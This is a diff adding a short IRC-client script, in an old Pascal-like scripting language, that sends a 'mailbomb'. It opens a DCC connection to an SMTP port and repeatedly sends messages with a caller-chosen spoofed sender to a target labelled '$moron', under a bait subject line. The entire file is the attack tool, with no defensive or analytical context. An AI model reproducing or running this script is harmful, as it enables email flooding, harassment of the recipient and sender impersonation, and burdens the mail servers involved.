@@ -1,0 +1,26 @@
+if $1 = 'start' then begin
+i  := 0;
+$times := $2;
+$from := $3;
+$moron := $4;
+$mess := *5;
+command('/enable mailbomb');
+command('/ctcp ', $me, ' dcc chat chat 2227594556 25');
+end;
+if $1 = 'mail' then begin
+command('ehlo root');
+if i <= strtoint($times) then
+begin
+i := i + 1;
+command('mail from: ', $from);
+command('rcpt to: ', $moron);
+command('data');
+command('subject: You have _got_ to read this!');
+command($mess);
+command('.');
+command('/runscript [mailbomb] mail');
+end;
+command('quit');
+command('/disable mailbomb');
+command('/close DCC-',$me);
+end;
